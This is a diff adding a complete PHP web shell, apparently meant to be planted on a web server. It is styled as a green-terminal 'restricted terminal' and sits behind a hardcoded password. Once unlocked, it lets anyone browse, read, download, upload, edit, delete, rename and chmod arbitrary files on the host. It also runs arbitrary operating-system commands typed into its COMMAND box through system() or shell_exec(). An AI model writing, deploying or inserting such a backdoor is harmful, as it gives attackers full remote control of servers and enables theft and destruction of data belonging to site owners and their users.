@@ -1,0 +1,309 @@
+<?php
+/* 0xfay TFM — terminal green edition. single-file, password gated.
+   password: d30123qwe */
+if (session_status() === PHP_SESSION_NONE) { @session_start(); }
+$PW = 'd30123qwe';
+$A  = !empty($_SESSION['tfm_ok']);
+
+if (isset($_POST['pass'])) {
+    if (hash_equals(hash('sha256', $PW), hash('sha256', (string)$_POST['pass']))) {
+        $_SESSION['tfm_ok'] = 1; $A = true;
+    } else { usleep(400000); $err = 'ACCESS DENIED'; }
+}
+if (isset($_GET['logout'])) { $_SESSION = []; @session_destroy(); header('Location: ?'); exit; }
+
+function h($s){ return htmlspecialchars((string)$s, ENT_QUOTES, 'UTF-8'); }
+function pth(){
+    $d = isset($_REQUEST['d']) ? (string)$_REQUEST['d'] : getcwd();
+    $r = @realpath($d);
+    return ($r && @is_dir($r)) ? $r : getcwd();
+}
+function sz($n){
+    if ($n === false) return '-';
+    $u=['B','K','M','G','T']; $i=0; $n=(float)$n;
+    while ($n >= 1024 && $i < 4) { $n/=1024; $i++; }
+    return ($i?number_format($n,1):(int)$n).$u[$i];
+}
+function url($p){ return '?d='.rawurlencode($p); }
+$ART = <<<ART
+  _____  _______ _ __   __     _    ____ ____ _____ ____ ____
+ / _ \ \/ /  ___/ \\ \ / /    / \  / ___/ ___| ____/ ___/ ___|
+| | | \  /| |_ / _ \\ V /    / _ \| |  | |   |  _| \___ \___ \
+| |_| /  \|  _/ ___ \| |    / ___ \ |__| |___| |___ ___) |__) |
+ \___/_/\_\_|/_/   \_\_|   /_/   \_\____\____|_____|____/____/
+ART;
+
+if (!$A) {
+    header('Content-Type: text/html; charset=utf-8');
+    ?><!doctype html><meta charset=utf-8><meta name=viewport content="width=device-width,initial-scale=1">
+<title>0XFAY ACCESS</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;
+font:14px/1.5 ui-monospace,"Cascadia Code",Menlo,Consolas,monospace;background:#000;
+color:#33ff66;text-shadow:0 0 6px rgba(51,255,102,.55)}
+body::after{content:"";position:fixed;inset:0;pointer-events:none;
+background:repeating-linear-gradient(0deg,rgba(0,0,0,0) 0 2px,rgba(0,0,0,.22) 2px 3px);
+mix-blend-mode:multiply}
+.card{background:#020803;border:1px solid #1c7a3c;border-radius:4px;padding:30px 34px 26px;
+width:min(720px,94vw);box-shadow:0 0 0 1px #0a3a1b,0 0 40px rgba(51,255,102,.18),inset 0 0 60px rgba(0,30,10,.7)}
+pre.art{margin:0 0 18px;font-size:11px;line-height:1.15;color:#5cff8f;overflow:auto;
+text-shadow:0 0 10px rgba(92,255,143,.7)}
+.tag{color:#1f9a4b;font-size:12px;letter-spacing:2px;margin-bottom:18px;text-transform:uppercase}
+.tag b{color:#33ff66}
+form{margin:0}
+.prompt{display:flex;align-items:center;gap:10px}
+.prompt span{color:#1f9a4b;white-space:nowrap}
+input[type=password]{flex:1;padding:11px 12px;background:#000;border:1px solid #1c7a3c;border-radius:3px;
+color:#33ff66;font:inherit;outline:none;letter-spacing:1px;
+box-shadow:inset 0 0 12px rgba(51,255,102,.10)}
+input[type=password]:focus{border-color:#33ff66;box-shadow:0 0 0 1px #33ff66,inset 0 0 12px rgba(51,255,102,.18)}
+button{width:100%;margin-top:14px;padding:11px;background:#0a2a14;color:#33ff66;
+border:1px solid #1c7a3c;border-radius:3px;font:inherit;letter-spacing:2px;cursor:pointer;text-transform:uppercase}
+button:hover{background:#0f4420;box-shadow:0 0 18px rgba(51,255,102,.35)}
+.err{color:#ff5555;font-size:12px;margin-top:12px;letter-spacing:1px;text-shadow:0 0 8px rgba(255,85,85,.5)}
+.foot{margin-top:16px;color:#176636;font-size:11px;letter-spacing:1px}
+</style>
+<div class=card>
+<pre class=art><?=h($ART)?></pre>
+<div class=tag>root@<b>kpk-learning</b> :: terminal access</div>
+<form method=post>
+<div class=prompt><span>┌──(0xfay㉿access)-[~]</span></div>
+<div class=prompt style="margin-top:8px"><span>└─$</span>
+<input type=password name=pass placeholder="enter access key" autofocus autocomplete=off required></div>
+<button>unlock</button>
+<?php if(!empty($err)) echo "<div class=err>[!] ".h($err)."</div>"; ?>
+</form>
+<div class=foot>0xfay x cyber alpha labs :: restricted terminal</div>
+</div>
+<?php
+    exit;
+}
+
+$d = pth();
+$msg = '';
+
+if (isset($_POST['up']) && !empty($_FILES['f']['name'])) {
+    $t = rtrim($d,'/').'/'.basename((string)$_FILES['f']['name']);
+    $msg = @move_uploaded_file($_FILES['f']['tmp_name'], $t) ? "UPLOAD OK: ".basename($t) : 'UPLOAD FAILED';
+}
+if (isset($_POST['save'])) {
+    $f = (string)$_POST['save'];
+    $n = @file_put_contents($f, (string)$_POST['body']);
+    $msg = ($n === false) ? 'SAVE FAILED' : "SAVED: $n bytes";
+}
+if (isset($_GET['del'])) {
+    $f=(string)$_GET['del'];
+    if (@is_dir($f) && !is_link($f)) { @rmdir($f) ? $msg='DIR DELETED' : $msg='DIR DELETE FAILED'; }
+    else { @unlink($f) ? $msg='FILE DELETED' : $msg='FILE DELETE FAILED'; }
+}
+if (isset($_POST['ren'])) {
+    $o=(string)$_POST['ren']; $n=(string)$_POST['to'];
+    if ($n !== '' && @rename($o, dirname($o).'/'.basename($n))) $msg='RENAME OK';
+    else $msg='RENAME FAILED';
+}
+if (isset($_POST['mkdir']) && trim((string)$_POST['mkdir'])!=='') {
+    $t=rtrim($d,'/').'/'.basename(trim((string)$_POST['mkdir']));
+    $msg = @mkdir($t) ? 'DIR CREATED' : 'MKDIR FAILED';
+}
+if (isset($_POST['newfile']) && trim((string)$_POST['newfile'])!=='') {
+    $t=rtrim($d,'/').'/'.basename(trim((string)$_POST['newfile']));
+    $msg = (@file_put_contents($t,'') !== false) ? 'FILE CREATED' : 'NEWFILE FAILED';
+}
+if (isset($_POST['chmod'])) {
+    $f=(string)$_POST['chmod']; $m=(string)$_POST['mode'];
+    $oct = intval($m, 8);
+    if ($oct > 0 && @chmod($f, $oct)) $msg='CHMOD '.$m.' OK'; else $msg='CHMOD FAILED';
+}
+$cmdOut = null;
+if (isset($_POST['cmd']) && (string)$_POST['cmd'] !== '') {
+    ob_start();
+    if (function_exists('system')) { @system((string)$_POST['cmd'].' 2>&1'); }
+    else { echo (string)@shell_exec((string)$_POST['cmd'].' 2>&1'); }
+    $cmdOut = ob_get_clean();
+    $msg = 'EXEC OK';
+}
+
+if (isset($_GET['dl'])) {
+    $f=(string)$_GET['dl'];
+    if (@is_file($f)) {
+        header('Content-Type: application/octet-stream');
+        header('Content-Disposition: attachment; filename="'.basename($f).'"');
+        header('Content-Length: '.(string)@filesize($f));
+        @readfile($f);
+    } else { http_response_code(404); echo 'no file'; }
+    exit;
+}
+$view = isset($_GET['view']) ? (string)$_GET['view'] : '';
+$edit = isset($_GET['edit']) ? (string)$_GET['edit'] : '';
+$isText=false; $content='';
+if ($view!=='' || $edit!=='') {
+    $t = ($edit!=='') ? $edit : $view;
+    if (@is_file($t)) {
+        $size = @filesize($t);
+        $content = ($size !== false && $size < 4194304) ? (string)@file_get_contents($t) : '';
+        $isText = (strlen($content) > 0 && !preg_match('/[\x00-\x08\x0e-\x1f]/', substr($content,0,4096))) || $size === 0;
+    }
+}
+
+header('Content-Type: text/html; charset=utf-8');
+?><!doctype html><meta charset=utf-8><meta name=viewport content="width=device-width,initial-scale=1">
+<title>0XFAY ACCESS · <?=h(basename($d))?></title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;font:13px/1.5 ui-monospace,"Cascadia Code",Menlo,Consolas,monospace;background:#000;color:#33ff66;text-shadow:0 0 5px rgba(51,255,102,.35)}
+body::after{content:"";position:fixed;inset:0;pointer-events:none;background:repeating-linear-gradient(0deg,rgba(0,0,0,0) 0 2px,rgba(0,0,0,.18) 2px 3px);mix-blend-mode:multiply}
+a{color:#5cff8f;text-decoration:none}a:hover{text-decoration:underline;text-shadow:0 0 8px rgba(92,255,143,.7)}
+.top{display:flex;align-items:center;gap:14px;padding:9px 16px;background:#030b05;border-bottom:1px solid #1c7a3c;position:sticky;top:0;z-index:5}
+.brand{font-weight:700;color:#5cff8f;letter-spacing:2px}
+.meta{color:#1f9a4b;font-size:11px}
+.spacer{flex:1}
+.wrap{padding:14px 16px;max-width:1280px}
+.art{font-size:7px;line-height:1.05;color:#1f9a4b;margin:0 0 10px;white-space:pre;overflow:auto}
+.crumbs{margin-bottom:12px;font-size:12.5px;word-break:break-all}
+.crumbs a{display:inline-block;padding:1px 4px}
+table{width:100%;border-collapse:collapse}
+th{text-align:left;font-weight:600;color:#1f9a4b;font-size:11px;text-transform:uppercase;letter-spacing:1px;padding:6px 8px;border-bottom:1px solid #1c7a3c}
+td{padding:5px 8px;border-bottom:1px solid #0c2f16;vertical-align:middle}
+tr:hover td{background:#03110a}
+.ic{width:22px}.sz{text-align:right;color:#1f9a4b;white-space:nowrap}
+.dt{color:#176636;white-space:nowrap;font-size:11px}
+.ops{white-space:nowrap;text-align:right}.ops a{margin-left:8px;font-size:11.5px}
+.danger{color:#ff5555!important}
+.panel{display:grid;grid-template-columns:repeat(auto-fit,minmax(300px,1fr));gap:12px;margin-top:20px}
+.card{background:#020803;border:1px solid #1c7a3c;border-radius:3px;padding:12px 14px}
+.card h3{margin:0 0 10px;font-size:11px;color:#1f9a4b;text-transform:uppercase;letter-spacing:1.5px}
+input,textarea,button{font:inherit}
+input[type=text],textarea{width:100%;background:#000;border:1px solid #1c7a3c;border-radius:3px;color:#33ff66;padding:7px 9px;outline:none;text-shadow:inherit}
+input[type=text]:focus,textarea:focus{border-color:#33ff66}
+textarea{min-height:380px;resize:vertical;line-height:1.45}
+.btn{background:#052010;color:#33ff66;border:1px solid #1c7a3c;border-radius:3px;padding:7px 11px;cursor:pointer;letter-spacing:1px;text-transform:uppercase}
+.btn:hover{background:#0a3a1b;box-shadow:0 0 14px rgba(51,255,102,.3)}
+.btn-p{background:#0a3a1b;border-color:#33ff66;color:#5cff8f}
+.btn-d{background:#1a0505;border-color:#7a1c1c;color:#ff5555}
+.row{display:flex;gap:8px;align-items:center}.row>*{flex:1}
+.banner{margin:0 0 12px;padding:8px 12px;border-radius:3px;font-size:12px;letter-spacing:1px}
+.ok{background:#03160b;border:1px solid #1c7a3c;color:#5cff8f}
+.err{background:#1a0505;border:1px solid #7a1c1c;color:#ff5555}
+pre{background:#000;border:1px solid #0c2f16;border-radius:3px;padding:10px 12px;overflow:auto;margin:10px 0 0;max-height:460px;white-space:pre-wrap;color:#33ff66}
+.tag{background:#052010;border-radius:3px;padding:1px 6px;font-size:11px;color:#1f9a4b}
+</style>
+<div class=top>
+  <span class=brand>0XFAY ACCESS</span>
+  <span class=meta><?=h(@php_uname('n'))?> · <?=h((string)@get_current_user())?> · PHP <?=h(PHP_VERSION)?></span>
+  <span class=spacer></span>
+  <a href="?d=<?=rawurlencode($d)?>&refresh=1">refresh</a>
+  <a href="?logout=1" class=danger>logout</a>
+</div>
+<div class=wrap>
+<pre class=art><?=h($ART)?></pre>
+<?php if ($msg !== ''): ?>
+  <div class="banner <?= (strpos($msg,'FAIL')!==false || strpos($msg,'GAGAL')!==false) ? 'err':'ok' ?>">[<?=h($msg)?>]</div>
+<?php endif; ?>
+
+<?php
+$parts = explode('/', trim($d,'/'));
+if ($d === '/') { $parts = []; }
+echo '<div class=crumbs><a href="?d=/">/</a>';
+$acc = '';
+foreach ($parts as $p) {
+    if ($p === '') continue;
+    $acc .= '/'.$p;
+    echo ' <span style="color:#0c2f16">/</span> <a href="'.h(url($acc)).'">'.h($p).'</a>';
+}
+echo '</div>';
+
+$ents = @scandir($d);
+if ($ents === false) { echo '<div class="banner err">[!] CANNOT READ DIR</div>'; }
+else {
+    $dirs=[]; $files=[];
+    foreach ($ents as $e) {
+        if ($e === '.' || $e === '..') continue;
+        $p = rtrim($d,'/').'/'.$e;
+        if (@is_dir($p)) $dirs[] = $e; else $files[] = $e;
+    }
+    sort($dirs, SORT_NATURAL|SORT_FLAG_CASE); sort($files, SORT_NATURAL|SORT_FLAG_CASE);
+    echo '<table><tr><th class=ic></th><th>NAME</th><th class=sz>SIZE</th><th class=dt>MODIFIED</th><th class=ops>ACTIONS</th></tr>';
+    $parent = dirname($d);
+    if ($d !== '/' && $d !== '.') {
+        echo '<tr><td class=ic>↩</td><td><a href="'.h(url($parent)).'">..</a></td><td class=sz>-</td><td class=dt>-</td><td class=ops></td></tr>';
+    }
+    foreach ($dirs as $e) {
+        $p = rtrim($d,'/').'/'.$e;
+        echo '<tr><td class=ic>▸</td><td><a href="'.h(url($p)).'"><b>'.h($e).'</b></a></td>';
+        echo '<td class=sz>dir</td><td class=dt>'.h(@date('Y-m-d H:i', (int)@filemtime($p))).'</td>';
+        echo '<td class=ops><a href="?d='.rawurlencode($d).'&del='.rawurlencode($p).'" class=danger onclick="return confirm(\'Hapus folder '.h($e).'?\')">DEL</a></td></tr>';
+    }
+    foreach ($files as $e) {
+        $p = rtrim($d,'/').'/'.$e;
+        echo '<tr><td class=ic>·</td><td><a href="?d='.rawurlencode($d).'&view='.rawurlencode($p).'">'.h($e).'</a></td>';
+        echo '<td class=sz>'.h(sz(@filesize($p))).'</td><td class=dt>'.h(@date('Y-m-d H:i', (int)@filemtime($p))).'</td>';
+        echo '<td class=ops><a href="?d='.rawurlencode($d).'&view='.rawurlencode($p).'">VIEW</a>';
+        echo '<a href="?d='.rawurlencode($d).'&edit='.rawurlencode($p).'">EDIT</a>';
+        echo '<a href="?d='.rawurlencode($d).'&dl='.rawurlencode($p).'">GET</a>';
+        echo '<a href="?d='.rawurlencode($d).'&del='.rawurlencode($p).'" class=danger onclick="return confirm(\'Hapus '.h($e).'?\')">DEL</a></td></tr>';
+    }
+    echo '</table>';
+    echo '<div class=meta style="margin-top:10px">'.count($dirs).' dirs · '.count($files).' files · <span class=tag>'.h($d).'</span></div>';
+}
+?>
+
+<?php if ($view !== '' ): ?>
+  <div class=card style="margin-top:18px">
+    <h3>FILE · <?=h($view)?></h3>
+    <?php if (!$isText): ?>
+      <div class="banner err">[!] binary or too large — use GET</div>
+    <?php else: ?>
+      <pre><?=h($content)?></pre>
+    <?php endif; ?>
+    <div class=row style="margin-top:10px"><a class=btn href="?d=<?=rawurlencode($d)?>&edit=<?=rawurlencode($view)?>">EDIT</a></div>
+  </div>
+<?php endif; ?>
+
+<?php if ($edit !== ''): ?>
+  <div class=card style="margin-top:18px">
+    <h3>EDIT · <?=h($edit)?></h3>
+    <form method=post>
+      <input type=hidden name=save value="<?=h($edit)?>">
+      <textarea name=body spellcheck=false><?=h($content)?></textarea>
+      <div class=row style="margin-top:10px"><button class="btn btn-p">SAVE</button>
+      <a class=btn href="?d=<?=rawurlencode($d)?>&view=<?=rawurlencode($edit)?>">CANCEL</a></div>
+    </form>
+  </div>
+<?php endif; ?>
+
+<div class=panel>
+  <div class=card>
+    <h3>UPLOAD</h3>
+    <form method=post enctype=multipart/form-data>
+      <input type=file name=f required style="color:#33ff66">
+      <div class=row style="margin-top:9px"><button class="btn btn-p" name=up value=1>UPLOAD</button></div>
+    </form>
+  </div>
+  <div class=card>
+    <h3>CREATE</h3>
+    <form method=post class=row><input type=text name=mkdir placeholder="dirname"><button class=btn>mkdir</button></form>
+    <form method=post class=row style="margin-top:8px"><input type=text name=newfile placeholder="filename"><button class=btn>touch</button></form>
+  </div>
+  <div class=card>
+    <h3>RENAME</h3>
+    <form method=post>
+      <input type=text name=ren placeholder="old path (abs)" style="margin-bottom:8px">
+      <div class=row><input type=text name=to placeholder="new name"><button class=btn>RENAME</button></div>
+    </form>
+    <h3 style="margin-top:14px">CHMOD</h3>
+    <form method=post>
+      <input type=text name=chmod placeholder="target path" style="margin-bottom:8px">
+      <div class=row><input type=text name=mode placeholder="0755" style="max-width:110px"><button class=btn>CHMOD</button></div>
+    </form>
+  </div>
+  <div class=card>
+    <h3>COMMAND</h3>
+    <form method=post>
+      <input type=text name=cmd placeholder="id; uname -a" autocomplete=off>
+      <div class=row style="margin-top:9px"><button class="btn btn-p">EXEC</button></div>
+    </form>
+    <?php if ($cmdOut !== null): ?><pre><?=h($cmdOut)?></pre><?php endif; ?>
+  </div>
+</div>
+</div>
